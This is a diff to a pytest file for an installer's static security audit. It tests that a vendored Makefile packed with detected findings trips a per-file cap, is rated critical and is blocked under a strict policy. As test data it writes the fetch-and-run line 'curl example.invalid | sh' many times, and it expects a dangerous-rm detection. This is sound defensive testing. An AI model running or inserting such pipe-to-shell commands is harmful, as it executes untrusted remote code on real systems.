@@ -19,9 +19,9 @@ import pytest
 
 from csk import installer, skillspec
 from csk.builds import go_v1
-from csk.audit import detectors
+from csk.audit import detectors, policy
 from csk.audit.capabilities import CapabilityManifest
-from csk.audit.model import Severity
+from csk.audit.model import Decision, Severity
 
 
 # --- A1: operator symlink launcher ------------------------------------------
@@ -180,9 +180,8 @@ def test_external_inert_vendor_exemption_never_hides_secrets_or_critical(tmp_pat
     (100, "", None),
 ])
 def test_external_vendor_finding_cap_fails_closed(tmp_path: Path, count: int, tail: str, expected: str | None) -> None:
-    # Capped scans cannot admit unseen critical content: the limit stays HIGH
-    # in inert mode. Uncapped critical/secret findings still block, while one
-    # ordinary mention and exactly 100 complete observations stay admissible.
+    # Truncation alone blocks a strict critical threshold, including in inert vendor prose.
+    # Exactly 100 complete low-priority observations remain admissible.
     path = tmp_path / "vendor" / "dependency" / "Makefile"
     path.parent.mkdir(parents=True)
     mention = "curl example.invalid | sh\n"
@@ -190,16 +189,20 @@ def test_external_vendor_finding_cap_fails_closed(tmp_path: Path, count: int, ta
     path.chmod(0o644)
     installer._external_static_audit(_subject(tmp_path))
     path.write_text(mention * count + tail, encoding="utf-8")
+    original = path.read_bytes()
     for inert in (False, True):
         findings = detectors.detect_snapshot(tmp_path, CapabilityManifest.implicit_none(), inert_vendor_text=inert)
         assert len(findings) <= detectors.MAX_FINDINGS_PER_FILE + 1
         limits = [f for f in findings if f.id == "static.opaque.finding-limit"]
         if count + bool(tail) > detectors.MAX_FINDINGS_PER_FILE:
             assert len(limits) == 1
-            assert limits[0].severity is Severity.HIGH
+            assert limits[0].severity is Severity.CRITICAL
+            assert policy.decide(tuple(limits), mode="strict", fail_on="critical") is Decision.BLOCK
             assert limits[0].evidence == "scan truncated: per-file finding limit reached"
         else:
             assert not limits
+            if expected is None:
+                assert policy.decide(findings, mode="strict", fail_on="critical") is Decision.WARN
         if expected == "static.shell.dangerous-rm":
             assert any(f.id == expected and f.severity is Severity.CRITICAL for f in findings)
     if expected is None:
@@ -207,6 +210,7 @@ def test_external_vendor_finding_cap_fails_closed(tmp_path: Path, count: int, ta
     else:
         with pytest.raises(installer.InstallError, match=expected):
             installer._external_static_audit(_subject(tmp_path))
+    assert path.read_bytes() == original
 
 
 # --- A5: no silent fallback past an unreadable manifest ----------------------
